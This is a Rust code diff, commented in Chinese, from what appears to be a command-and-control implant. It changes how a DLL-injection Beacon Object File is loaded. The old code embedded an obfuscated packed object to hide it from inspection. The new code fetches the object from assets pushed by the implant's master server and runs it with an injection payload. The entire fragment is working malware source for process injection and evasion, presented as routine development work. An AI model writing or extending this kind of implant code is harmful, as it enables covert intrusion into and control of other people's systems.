@@ -18,13 +18,10 @@ use crate::config::SpecterConfig;
 use super::parse_bytes_le;
 use super::{DispatchResult, Response, error_output_response, parse_u32_le, write_u32_le};
 
-/// `bofs/inject/inject.c` 编译出的 COFF 目标文件，仅 Windows 参与编译。
-#[cfg(windows)]
-const INJECT_BOF_PACKED: &[u8] = include_bytes!(concat!(env!("OUT_DIR"), "/inject.o.obf"));
-/// 打包态目标文件；首次使用时解包并缓存，产物里不出现 COFF 明文。
-#[cfg(windows)]
+/// 仅测试构建直接读取 `.o` 校验 COFF 头；生产构建从 master 下发的资产缓存取。
+#[cfg(test)]
 static INJECT_BOF_OBJECT: std::sync::LazyLock<Vec<u8>> =
-    std::sync::LazyLock::new(|| crate::bof_blob::unpack(INJECT_BOF_PACKED));
+    std::sync::LazyLock::new(|| include_bytes!("../../bofs/inject/inject.o").to_vec());
 
 /// 注入类 BOF 的选择字段：`CommandInjectDll`（22）。
 #[cfg(windows)]
@@ -55,7 +52,14 @@ fn run_inject_bof(
     args.extend_from_slice(&selector.to_le_bytes());
     args.extend_from_slice(payload);
 
-    match run_once(&INJECT_BOF_OBJECT, &args, request_id) {
+    let object = match super::asset::object("inject") {
+        Ok(object) => object,
+        Err(message) => {
+            warn!(%message, "Injection: BOF asset unavailable");
+            return error_output_response(&format!("Injection: BOF asset unavailable: {message}"));
+        }
+    };
+    match run_once(&object, &args, request_id) {
         Ok(chunks) => DispatchResult::MultiRespond(
             chunks.into_iter().map(|chunk| Response::new(command, chunk)).collect(),
         ),
